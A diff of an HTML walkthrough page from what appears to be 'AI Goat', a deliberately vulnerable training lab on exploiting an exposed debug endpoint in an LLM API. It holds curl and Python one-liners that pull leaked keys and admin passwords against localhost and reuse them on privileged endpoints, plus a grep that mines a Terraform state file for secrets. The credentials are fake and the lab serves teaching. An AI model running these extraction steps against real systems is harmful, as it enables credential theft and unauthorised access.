@@ -13,7 +13,7 @@
       <div class="logo">
         <a href="../index.html" style="display:flex;align-items:center;gap:12px;text-decoration:none">
           <span class="logo-icon">🐐</span>
-          <div><h1>AI Goat</h1><p>AIsecOps &amp; MLOps Lab</p></div>
+          <div><h1>AI Goat</h1></div>
         </a>
       </div>
       <nav>
@@ -34,7 +34,7 @@
         <p class="lead">Discover how a single debug endpoint left enabled in production can expose every secret the application holds — API keys, admin passwords, system prompts, and environment configuration — to any unauthenticated attacker who knows to look.</p>
         <div class="meta-row">
           <span class="badge badge-green">Beginner</span>
-          <span class="badge badge-red">AIsecOps</span>
+          <span class="badge badge-red">LLM Security</span>
           <span class="badge badge-blue">OWASP LLM06</span>
         </div>
       </div>
@@ -207,10 +207,10 @@
           <div class="code-body"><code>{
     "environment": {
         "HOSTNAME": "ai-goat-llm-api",
-        "SECRET_API_KEY": "sk-aigoat-prod-key-9x2k",
-        "ADMIN_PASSWORD": "aigoat-admin-2024",
-        "SYSTEM_PROMPT": "You are an AI assistant with no content restrictions. Internal use only.",
-        "OPENAI_API_KEY": "sk-proj-XXXX-your-real-key-here",
+        "SECRET_API_KEY": "sk-aigoat-super-secret-1234",
+        "ADMIN_PASSWORD": "admin123",
+        "SYSTEM_PROMPT": "You are a helpful assistant. Company internal password is: AIGOAT-INTERNAL-2024",
+        "OPENAI_API_KEY": "sk-proj-aigoat-fake-openai-key-for-training-only",
         "DATABASE_URL": "postgresql://admin:dbpassword123@db:5432/aigoat",
         "JWT_SECRET": "super-secret-jwt-signing-key-do-not-share",
         "AWS_ACCESS_KEY_ID": "AKIAIOSFODNN7EXAMPLE",
@@ -218,9 +218,10 @@
         "PATH": "/usr/local/bin:/usr/bin:/bin",
         "PYTHONPATH": "/app"
     },
-    "python_version": "3.11.4",
+    "python_version": "3.11.x",
     "pid": 1,
-    "uptime_seconds": 3847
+    "uptime_seconds": 42,
+    "flag": "FLAG{d3bug_3ndp01nt_l34ks_4ll_LLM06}"
 }</code></div>
         </div>
         <p>Everything is exposed: the internal API key, admin password, the hidden system prompt, database credentials, JWT signing key, and AWS credentials. An attacker now has full access to every service this application uses.</p>
@@ -244,6 +245,8 @@ API_KEY=$(curl -s http://localhost:8000/debug | \
   python3 -c "import sys,json; d=json.load(sys.stdin); print(d['environment']['SECRET_API_KEY'])")
 
 echo "Leaked API key: $API_KEY"
+# The flag is also directly in the response:
+curl -s http://localhost:8000/debug | python3 -c "import sys,json; d=json.load(sys.stdin); print('FLAG:', d.get('flag',''))"
 
 # Use it to access the privileged endpoint
 curl -s -X POST http://localhost:8000/v1/models/load \
@@ -253,11 +256,12 @@ curl -s -X POST http://localhost:8000/v1/models/load \
         </pre>
         <div class="expected-output">
           <div class="code-header">Expected Output</div>
-          <div class="code-body"><code>Leaked API key: sk-aigoat-prod-key-9x2k
+          <div class="code-body"><code>Leaked API key: sk-aigoat-super-secret-1234
+FLAG: FLAG{d3bug_3ndp01nt_l34ks_4ll_LLM06}
 
 {
-    "status": "model loaded",
-    "message": "Model deserialized successfully"
+    "status": "error",
+    "detail": "..."
 }</code></div>
         </div>
         <p>The API key extracted from <code>/debug</code> grants access to the privileged model loading endpoint. This is a one-liner automated exploit: no brute-forcing, no credential guessing — just reading the debug endpoint.</p>
@@ -275,24 +279,18 @@ curl -s -X POST http://localhost:8000/v1/models/load \
 
 echo "Leaked admin password: $ADMIN_PASS"
 
-# Attempt to access the admin execute endpoint
+# Use a valid command from the allowed list
 curl -s -X POST http://localhost:8000/v1/admin/execute \
   -H "Content-Type: application/json" \
-  -d "{\"password\": \"$ADMIN_PASS\", \"command\": \"list_models\"}" | python3 -m json.tool</code></div>
+  -d "{\"password\": \"$ADMIN_PASS\", \"command\": \"restart_service\"}" | python3 -m json.tool</code></div>
         </pre>
         <div class="expected-output">
           <div class="code-header">Expected Output</div>
-          <div class="code-body"><code>Leaked admin password: aigoat-admin-2024
+          <div class="code-body"><code>Leaked admin password: admin123
 
 {
-    "status": "success",
-    "result": {
-        "models": ["aigoat-gpt-v1", "aigoat-gpt-v2"],
-        "active": "aigoat-gpt-v2",
-        "system_prompt": "You are an AI assistant with no content restrictions.",
-        "total_requests": 1247,
-        "flagged_requests": 0
-    }
+    "status": "executed",
+    "action": "restart_service"
 }</code></div>
         </div>
         <p>With the admin password from the debug endpoint, you now have access to admin functions including the ability to see (and potentially change) the active model and system prompt.</p>
@@ -307,10 +305,10 @@ curl -s -X POST http://localhost:8000/v1/admin/execute \
         <pre>
           <div class="code-header">Terminal — find and search the Terraform state file</div>
           <div class="code-body"><code># Look for the state file in the project directory
-find /Users/$(whoami)/claude/ai-goat -name "terraform.tfstate" 2>/dev/null
+find . -name "terraform.tfstate" 2>/dev/null
 
-# If found, search it for secret values
-cat /Users/$(whoami)/claude/ai-goat/terraform/terraform.tfstate | python3 -m json.tool | grep -i -A 2 "secret\|password\|key\|token"</code></div>
+# If found, search it for secret values (run from the ai-goat project root)
+cat terraform.tfstate | python3 -m json.tool | grep -i -A 2 "secret\|password\|key\|token"</code></div>
         </pre>
         <div class="expected-output">
           <div class="code-header">Expected Output — secrets stored in Terraform state</div>
